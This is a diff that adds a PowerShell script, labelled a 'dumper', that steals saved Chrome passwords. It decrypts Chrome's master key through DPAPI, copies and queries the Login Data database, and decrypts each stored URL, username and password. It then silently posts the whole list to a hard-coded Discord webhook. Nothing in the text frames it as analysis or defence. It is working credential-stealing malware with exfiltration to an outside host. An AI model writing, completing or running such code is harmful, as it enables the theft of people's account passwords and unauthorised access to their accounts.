@@ -1,0 +1,73 @@
+# Function to get Chrome master key
+function Get-ChromeMasterKey {
+    $localStatePath = "$env:LOCALAPPDATA\Google\Chrome\User Data\Local State"
+    if (Test-Path $localStatePath) {
+        try {
+            $localState = Get-Content $localStatePath | ConvertFrom-Json
+            $encryptedKey = [System.Convert]::FromBase64String($localState.os_crypt.encrypted_key)
+            $encryptedKey = $encryptedKey[5..$encryptedKey.Length]
+            return [System.Security.Cryptography.ProtectedData]::Unprotect($encryptedKey, $null, [System.Security.Cryptography.DataProtectionScope]::CurrentUser)
+        } catch {
+            return $null
+        }
+    }
+    return $null
+}
+
+# Function to decrypt password
+function Decrypt-Password {
+    param ([byte[]]$EncryptedValue, [byte[]]$Key)
+    try {
+        $iv = $EncryptedValue[3..14]
+        $payload = $EncryptedValue[15..$encryptedValue.Length]
+        $aes = New-Object System.Security.Cryptography.AesGcm
+        $decrypted = New-Object byte[] $payload.Length
+        $aes.Decrypt($iv, $payload, $null, $decrypted, $Key)
+        return [System.Text.Encoding]::UTF8.GetString($decrypted)
+    } catch {
+        return "Decryption Failed"
+    }
+}
+
+# Main dumper
+$masterKey = Get-ChromeMasterKey
+if ($masterKey -eq $null) { exit }
+
+$loginDataPath = "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data"
+if (Test-Path $loginDataPath) {
+    try {
+        Copy-Item $loginDataPath "$env:TEMP\LoginDataCopy.db" -Force
+        Add-Type -Path "C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Data.SQLite\v4.0_1.0.118.0__db937bc2d44ff139\System.Data.SQLite.dll"  # Adjust if SQLite not installed; or install via NuGet if needed, but assume .NET has it
+        $conn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$env:TEMP\LoginDataCopy.db")
+        $conn.Open()
+        $cmd = $conn.CreateCommand()
+        $cmd.CommandText = "SELECT origin_url, username_value, password_value FROM logins"
+        $reader = $cmd.ExecuteReader()
+        $passwords = @()
+        while ($reader.Read()) {
+            $url = $reader.GetString(0)
+            $username = $reader.GetString(1)
+            $encryptedPass = $reader.GetValue(2) -as [byte[]]
+            if ($encryptedPass.Length -gt 0) {
+                if ($encryptedPass[0] -eq 118) {  # v10+ AES-GCM
+                    $password = Decrypt-Password -EncryptedValue $encryptedPass -Key $masterKey
+                } else {  # Older DPAPI
+                    $password = [System.Text.Encoding]::UTF8.GetString([System.Security.Cryptography.ProtectedData]::Unprotect($encryptedPass, $null, [System.Security.Cryptography.DataProtectionScope]::CurrentUser))
+                }
+                $passwords += "URL: $url | Username: $username | Password: $password"
+            }
+        }
+        $reader.Close()
+        $conn.Close()
+        Remove-Item "$env:TEMP\LoginDataCopy.db" -Force -ErrorAction SilentlyContinue
+
+        # Send to webhook if any passwords found
+        if ($passwords.Count -gt 0) {
+            $webhook = "https://discord.com/api/webhooks/1409863952166551633/U3Sot0SdqsTpSK8DzHUgRqU22DzfX4JcPUnnbpdDF6Fnp5a9VSQhxg3YZICmJb06-dM7"
+            $body = @{data = ($passwords -join "`n")} | ConvertTo-Json
+            Invoke-WebRequest -Uri $webhook -Method Post -ContentType "application/json" -Body $body -UseBasicParsing -ErrorAction SilentlyContinue
+        }
+    } catch {
+        # Silent fail
+    }
+}
